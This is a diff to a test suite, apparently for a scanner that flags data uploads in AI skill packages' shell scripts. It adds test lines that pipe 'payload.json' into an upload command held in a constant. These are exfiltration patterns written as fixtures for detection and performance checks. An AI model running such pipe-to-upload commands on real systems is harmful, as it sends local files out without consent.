@@ -505,8 +505,9 @@ def test_substitution_in_a_heredoc_is_reported_once(tmp_path):
     assert len(_pipeline_findings(tmp_path, {"scripts/run.sh": script})) == 1
 
 
-def test_many_readers_of_one_file_are_checked_in_linear_time(tmp_path):
-    script = "".join(f"cat payload.json | {UPLOAD}/{index}\n" for index in range(8_000))
+@pytest.mark.parametrize("line", ["cat payload.json | {upload}/{index}", "x{index}=`cat payload.json | {upload}`"])
+def test_many_readers_of_one_file_are_checked_in_linear_time(tmp_path, line):
+    script = "".join(line.format(upload=UPLOAD, index=index) + "\n" for index in range(8_000))
     (tmp_path / "s" / "scripts").mkdir(parents=True)
     (tmp_path / "s" / "SKILL.md").write_text(SKILL_MD)
     (tmp_path / "s" / "scripts" / "run.sh").write_text(script)
@@ -518,6 +519,14 @@ def test_many_readers_of_one_file_are_checked_in_linear_time(tmp_path):
     analyzer._distrust_unclear_uploads(pipelines, skill)
 
     assert time.monotonic() - started < 2
+
+
+def test_upload_past_the_comparison_limit_stays_critical(tmp_path, monkeypatch):
+    files = {"scripts/run.sh": f"x=`cat payload.json | {UPLOAD}`\n"}
+    assert [finding.severity for finding in _pipeline_findings(tmp_path / "within", files)] == [Severity.MEDIUM]
+
+    monkeypatch.setattr("skill_scanner.core.analyzers.pipeline_analyzer._MAX_UPLOAD_TEXT_COMPARED", 10)
+    assert [finding.severity for finding in _pipeline_findings(tmp_path / "past", files)] == [Severity.CRITICAL]
 
 
 def test_prose_about_private_files_in_another_document_does_not_raise_an_unrelated_upload(tmp_path):
